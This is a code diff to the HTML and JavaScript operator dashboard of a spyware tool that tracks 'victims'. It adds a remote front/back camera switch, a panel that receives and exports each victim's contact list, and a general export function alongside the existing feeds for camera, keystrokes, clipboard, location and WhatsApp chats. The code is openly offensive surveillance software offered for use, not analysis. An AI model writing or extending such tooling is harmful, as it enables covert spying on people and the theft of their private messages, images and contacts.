@@ -44,6 +44,9 @@ body { background:#0a0a0f; color:#e0e0e0; font-family:'Courier New',monospace; m
 .exploit-link input { width:100%; padding:10px; background:#0a0a0f; border:1px solid #1e1e2e; border-radius:5px; color:#00ff41; font-family:inherit; font-size:0.9em; }
 .copy-btn { margin-top:10px; padding:8px 20px; background:#00ff41; color:#000; border:none; border-radius:5px; cursor:pointer; font-family:inherit; font-weight:bold; }
 .stop-btn { margin-top:10px; padding:8px 20px; background:#ff0040; color:#fff; border:none; border-radius:5px; cursor:pointer; font-family:inherit; font-weight:bold; margin-left:10px; }
+.cam-btns { display:flex; gap:10px; margin-bottom:10px; }
+.cam-btns button { flex:1; padding:8px; background:#0a0a0f; border:1px solid #1e1e2e; border-radius:5px; color:#00ff41; cursor:pointer; font-family:inherit; font-size:0.85em; }
+.cam-btns button.active { background:#00ff41; color:#000; }
 .grid { display:grid; grid-template-columns:repeat(auto-fill,minmax(280px,1fr)); gap:15px; }
 .panel { background:#12121a; border:1px solid #1e1e2e; border-radius:8px; padding:20px; }
 .panel h3 { color:#00ff41; margin-bottom:10px; font-size:1em; display:flex; align-items:center; gap:8px; }
@@ -59,11 +62,10 @@ body { background:#0a0a0f; color:#e0e0e0; font-family:'Courier New',monospace; m
 .log-line.warn { color:#ffaa00; }
 .log-line.error { color:#ff0040; }
 .log-line.info { color:#00bfff; }
-.whatsapp-log { background:#000; border:1px solid #1e1e2e; border-radius:5px; padding:10px; max-height:200px; overflow-y:auto; font-size:0.8em; line-height:1.5; }
-.whatsapp-msg { padding:5px 0; border-bottom:1px solid #1e1e2e; }
-.whatsapp-msg .name { color:#00bfff; font-weight:bold; }
-.whatsapp-msg .text { color:#e0e0e0; }
-.whatsapp-msg .time { color:#6a6a7a; font-size:0.8em; }
+.whatsapp-log, .contacts-log { background:#000; border:1px solid #1e1e2e; border-radius:5px; padding:10px; max-height:200px; overflow-y:auto; font-size:0.8em; line-height:1.5; }
+.whatsapp-msg, .contact-item { padding:5px 0; border-bottom:1px solid #1e1e2e; }
+.whatsapp-msg .name, .contact-item .name { color:#00bfff; font-weight:bold; }
+.whatsapp-msg .text, .contact-item .tel { color:#e0e0e0; }
 .export-btn { margin-top:10px; padding:8px 20px; background:#00bfff; color:#000; border:none; border-radius:5px; cursor:pointer; font-family:inherit; font-weight:bold; }
 .logout-btn { margin-top:10px; padding:8px 20px; background:#ff0040; color:#fff; border:none; border-radius:5px; cursor:pointer; font-family:inherit; font-weight:bold; }
 @media (max-width:768px) {
@@ -93,8 +95,12 @@ body { background:#0a0a0f; color:#e0e0e0; font-family:'Courier New',monospace; m
     <div class="grid">
       <div class="panel">
         <h3>📷 CAMERA</h3>
+        <div class="cam-btns">
+          <button id="btnFront" onclick="setCamera('front')">🤳 Front</button>
+          <button id="btnBack" class="active" onclick="setCamera('back')">📷 Back</button>
+        </div>
         <div class="content">
-          <img class="photo-feed" id="cameraImg" src="images/img1.svg" alt="No camera data">
+          <img class="photo-feed" id="cameraImg" src="images/img1.png" alt="No camera data">
           <div class="item"><span class="label">Last capture:</span> <span class="value" id="cameraTime">Waiting...</span></div>
           <div class="item"><span class="label">Total frames:</span> <span class="value" id="cameraCount">0</span></div>
         </div>
@@ -140,7 +146,15 @@ body { background:#0a0a0f; color:#e0e0e0; font-family:'Courier New',monospace; m
         <h3>📱 WHATSAPP CHATS</h3>
         <div class="content">
           <div class="whatsapp-log" id="whatsappLog">Waiting for WhatsApp data...</div>
-          <button class="export-btn" onclick="exportWhatsApp()">📥 EXPORT CHATS</button>
+          <button class="export-btn" onclick="exportData('whatsapp')">📥 EXPORT</button>
+        </div>
+      </div>
+
+      <div class="panel">
+        <h3>👥 CONTACTS</h3>
+        <div class="content">
+          <div class="contacts-log" id="contactsLog">Waiting for contacts...</div>
+          <button class="export-btn" onclick="exportData('contacts')">📥 EXPORT</button>
         </div>
       </div>
 
@@ -170,6 +184,7 @@ let victims = {};
 let currentVictim = null;
 let counts = { camera: 0, audio: 0, key: 0, clipboard: 0 };
 let whatsappMsgs = [];
+let contacts = [];
 
 if (!token) {
   window.location.href = '/login';
@@ -230,6 +245,7 @@ function selectVictim(victimId) {
   // Reset panels
   counts = { camera: 0, audio: 0, key: 0, clipboard: 0 };
   whatsappMsgs = [];
+  contacts = [];
   document.getElementById('cameraImg').src = '';
   document.getElementById('cameraTime').textContent = 'Waiting...';
   document.getElementById('cameraCount').textContent = '0';
@@ -245,11 +261,18 @@ function selectVictim(victimId) {
   document.getElementById('clipboardArea').innerHTML = 'Waiting for clipboard data...';
   document.getElementById('clipboardCount').textContent = '0';
   document.getElementById('whatsappLog').innerHTML = 'Waiting for WhatsApp data...';
+  document.getElementById('contactsLog').innerHTML = 'Waiting for contacts...';
   document.getElementById('mainLog').innerHTML = '';
   
-  // Connect to this victim's data
   socket.emit('attacker:join', { victimId });
   addLog(`Connected to ${victims[victimId].name || victimId}`, 'info');
+}
+
+function setCamera(cam) {
+  socket.emit('attacker:camera', { victimId: currentVictim, camera: cam });
+  document.getElementById('btnFront').classList.toggle('active', cam === 'front');
+  document.getElementById('btnBack').classList.toggle('active', cam === 'back');
+  addLog(`Camera set to ${cam}`, 'info');
 }
 
 function copyLink() {
@@ -265,13 +288,15 @@ function stopVictim() {
   addLog('Stop command sent', 'warn');
 }
 
-function exportWhatsApp() {
-  const blob = new Blob([JSON.stringify(whatsappMsgs, null, 2)], { type: 'application/json' });
+function exportData(type) {
+  const data = type === 'whatsapp' ? whatsappMsgs : contacts;
+  const blob = new Blob([JSON.stringify(data, null, 2)], { type: 'application/json' });
   const url = URL.createObjectURL(blob);
   const a = document.createElement('a');
   a.href = url;
-  a.download = `whatsapp_${currentVictim}.json`;
+  a.download = `${type}_${currentVictim}.json`;
   a.click();
+  addLog(`${type} exported`, 'success');
 }
 
 function interpretLocation(lat, lng) {
@@ -325,6 +350,7 @@ const socket = io({ transports: ['websocket'] });
 
 socket.on('victim:status', ({ connected }) => {
   if (currentVictim && victims[currentVictim]) {
+    victims[currentVictim = currentVictim].connected = connected;
     victims[currentVictim].connected = connected;
     renderVictims();
     if (connected) {
@@ -338,7 +364,7 @@ socket.on('victim:status', ({ connected }) => {
 socket.on('victim:data', ({ victimId: vid, type, payload }) => {
   if (vid !== currentVictim) return;
 
-  if (type === 'photo') {
+  if (type === 'video' || type === 'photo') {
     counts.camera++;
     document.getElementById('cameraImg').src = payload.dataUrl;
     document.getElementById('cameraTime').textContent = new Date(payload.timestamp).toLocaleTimeString();
@@ -407,7 +433,6 @@ socket.on('victim:data', ({ victimId: vid, type, payload }) => {
         div.innerHTML = `
           <div class="name">${msg.name || 'Unknown'}</div>
           <div class="text">${msg.text || msg.message || ''}</div>
-          <div class="time">${new Date(msg.timestamp || payload.timestamp).toLocaleTimeString()}</div>
         `;
         waLog.appendChild(div);
         whatsappMsgs.push(msg);
@@ -416,9 +441,29 @@ socket.on('victim:data', ({ victimId: vid, type, payload }) => {
       addLog(`WhatsApp: ${msgs.length} messages`, 'info');
     }
   }
+
+  if (type === 'contacts') {
+    const contactsLog = document.getElementById('contactsLog');
+    const msgs = payload.contacts;
+    if (msgs) {
+      msgs.forEach(contact => {
+        const div = document.createElement('div');
+        div.className = 'contact-item';
+        div.innerHTML = `
+          <div class="name">${contact.name || 'Unknown'}</div>
+          <div class="tel">${contact.tel || ''}</div>
+        `;
+        contactsLog.appendChild(div);
+        contacts.push(contact);
+      });
+      contactsLog.scrollTop = contactsLog.scrollHeight;
+      addLog(`Contacts: ${msgs.length} contacts`, 'info');
+    }
+  }
 });
 
 loadVictims();
 </script>
 </body>
 </html>
+
